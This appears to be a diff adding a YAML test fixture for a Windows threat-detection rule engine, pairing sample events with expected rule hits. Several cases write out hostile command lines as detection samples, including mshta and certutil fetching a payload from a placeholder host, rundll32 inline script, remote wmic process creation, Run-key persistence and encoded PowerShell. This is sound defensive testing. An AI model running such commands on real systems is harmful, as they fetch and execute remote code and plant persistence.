@@ -1,0 +1,338 @@
+cases:
+  - name: Office launches PowerShell
+    expected: [R001]
+    event:
+      source: process
+      type: process_start
+      details:
+        parent_name: winword.exe
+        name: powershell.exe
+
+  - name: Office launches a document viewer
+    expected: []
+    event:
+      source: process
+      type: process_start
+      details:
+        parent_name: winword.exe
+        name: notepad.exe
+
+  - name: Explorer launches ordinary PowerShell inventory
+    expected: []
+    event:
+      source: process
+      type: process_start
+      details:
+        parent_name: explorer.exe
+        name: powershell.exe
+        cmdline: powershell.exe -NoProfile -Command Get-Process
+
+  - name: failed logon in Security log
+    expected: [R002]
+    event:
+      source: eventlog
+      type: eventlog_entry
+      details:
+        log_type: Security
+        event_id: 4625
+
+  - name: successful logon in Security log
+    expected: []
+    event:
+      source: eventlog
+      type: eventlog_entry
+      details:
+        log_type: Security
+        event_id: 4624
+
+  - name: high-risk submitted URL
+    expected: [R003]
+    event:
+      source: upload_url
+      type: url_check
+      details:
+        url: https://example.invalid/login
+        severity: High
+
+  - name: medium-risk submitted URL
+    expected: []
+    event:
+      source: upload_url
+      type: url_check
+      details:
+        url: https://example.invalid/
+        severity: Medium
+
+  - name: remote mshta script
+    expected: [R004]
+    event:
+      source: process
+      type: process_start
+      details:
+        name: mshta.exe
+        cmdline: mshta.exe https://example.invalid/payload.hta
+
+  - name: local mshta help file
+    expected: []
+    event:
+      source: process
+      type: process_start
+      details:
+        name: mshta.exe
+        cmdline: 'mshta.exe C:\Program Files\Vendor\help.hta'
+
+  - name: rundll32 inline script
+    expected: [R005]
+    event:
+      source: process
+      type: process_start
+      details:
+        name: rundll32.exe
+        cmdline: 'rundll32.exe javascript:"\..\mshtml,RunHTMLApplication"'
+
+  - name: rundll32 control panel launch
+    expected: []
+    event:
+      source: process
+      type: process_start
+      details:
+        name: rundll32.exe
+        cmdline: rundll32.exe shell32.dll,Control_RunDLL
+
+  - name: certutil downloads a file
+    expected: [R006]
+    event:
+      source: process
+      type: process_start
+      details:
+        name: certutil.exe
+        cmdline: certutil.exe -urlcache -split -f https://example.invalid/payload
+
+  - name: certutil hashes a local file
+    expected: []
+    event:
+      source: process
+      type: process_start
+      details:
+        name: certutil.exe
+        cmdline: certutil.exe -hashfile application.exe SHA256
+
+  - name: certutil decodes a file
+    expected: [R021]
+    event:
+      source: process
+      type: process_start
+      details:
+        name: certutil.exe
+        cmdline: certutil.exe -decode payload.txt payload.exe
+
+  - name: remote wmic process creation
+    expected: [R007]
+    event:
+      source: process
+      type: process_start
+      details:
+        name: wmic.exe
+        cmdline: 'wmic /node:"WORKSTATION02" process call create "notepad.exe"'
+
+  - name: local wmic inventory query
+    expected: []
+    event:
+      source: process
+      type: process_start
+      details:
+        name: wmic.exe
+        cmdline: wmic os get caption,version
+
+  - name: scheduled task query with switch-like task name
+    expected: []
+    event:
+      source: process
+      type: process_start
+      details:
+        name: schtasks.exe
+        cmdline: 'schtasks.exe /query /tn "Nightly /create reports"'
+
+  - name: local scheduled task creation
+    expected: [R008]
+    event:
+      source: process
+      type: process_start
+      details:
+        name: schtasks.exe
+        cmdline: schtasks.exe /create /tn DemoTask /tr updater.exe
+
+  - name: scheduled task created in Windows event log
+    expected: [R009]
+    event:
+      source: eventlog
+      type: eventlog_entry
+      details:
+        log_type: Security
+        event_id: 4698
+
+  - name: unrelated Windows event
+    expected: []
+    event:
+      source: eventlog
+      type: eventlog_entry
+      details:
+        event_id: 4624
+
+  - name: registry Run-key inventory query
+    expected: []
+    event:
+      source: process
+      type: process_start
+      details:
+        name: reg.exe
+        cmdline: 'reg query HKCU\Software\Microsoft\Windows\CurrentVersion\Run'
+
+  - name: registry Run-key persistence modification
+    expected: [R010]
+    event:
+      source: process
+      type: process_start
+      details:
+        name: reg.exe
+        cmdline: 'reg add HKCU\Software\Microsoft\Windows\CurrentVersion\Run /v Demo /d updater.exe'
+
+  - name: Security audit log cleared
+    expected: [R011]
+    event:
+      source: eventlog
+      type: eventlog_entry
+      details:
+        log_type: Security
+        event_id: 1102
+
+  - name: other Windows log cleared
+    expected: []
+    event:
+      source: eventlog
+      type: eventlog_entry
+      details:
+        log_type: System
+        event_id: 1102
+
+  - name: Microsoft Defender configuration changed
+    expected: [R012]
+    event:
+      source: eventlog
+      type: eventlog_entry
+      details:
+        source_name: Microsoft-Windows-Windows Defender
+        event_id: 5007
+
+  - name: other provider event with matching numeric ID
+    expected: []
+    event:
+      source: eventlog
+      type: eventlog_entry
+      details:
+        source_name: OtherProvider
+        event_id: 5007
+
+  - name: local user account created
+    expected: [R013]
+    event:
+      source: eventlog
+      type: eventlog_entry
+      details:
+        log_type: Security
+        event_id: 4720
+
+  - name: unrelated Security event
+    expected: []
+    event:
+      source: eventlog
+      type: eventlog_entry
+      details:
+        log_type: Security
+        event_id: 4624
+
+  - name: executable with double file extension
+    expected: [R014]
+    event:
+      source: filesystem
+      type: file_created
+      details:
+        path: C:\Users\demo\Downloads\invoice.pdf.exe
+
+  - name: ordinary PDF document created
+    expected: []
+    event:
+      source: filesystem
+      type: file_created
+      details:
+        path: C:\Users\demo\Downloads\invoice.pdf
+
+  - name: local development service on common port
+    expected: []
+    event:
+      source: network
+      type: connection
+      details:
+        remote_addr: 127.0.0.1:4444
+
+  - name: browser connects to ordinary HTTPS service
+    expected: []
+    event:
+      source: network
+      type: connection
+      details:
+        process_name: browser.exe
+        local_addr: 10.0.0.12:51000
+        remote_addr: 198.51.100.25:443
+        status: ESTABLISHED
+
+  - name: remote connection to common C2 port
+    expected: [R015]
+    event:
+      source: network
+      type: connection
+      details:
+        remote_addr: 192.0.2.44:4444
+
+  - name: failed password in uploaded log
+    expected: [R016]
+    event:
+      source: upload_log
+      type: log_line
+      details:
+        message: Failed password for demo from 192.0.2.44
+
+  - name: encoded PowerShell in uploaded log
+    expected: [R017]
+    event:
+      source: upload_log
+      type: log_line
+      details:
+        process: powershell.exe
+        message: powershell.exe -enc encoded-payload
+
+  - name: scheduled task created in uploaded log
+    expected: [R018]
+    event:
+      source: upload_log
+      type: log_line
+      details:
+        message: "Scheduled task created: DemoTask"
+
+  - name: high-risk submitted email
+    expected: [R019]
+    event:
+      source: upload_email
+      type: email_header
+      details:
+        subject: Monthly project update
+        severity: High
+
+  - name: verification-themed email subject
+    expected: [R020]
+    event:
+      source: upload_email
+      type: email_header
+      details:
+        subject: "Urgent: verify account password"
+        severity: Medium
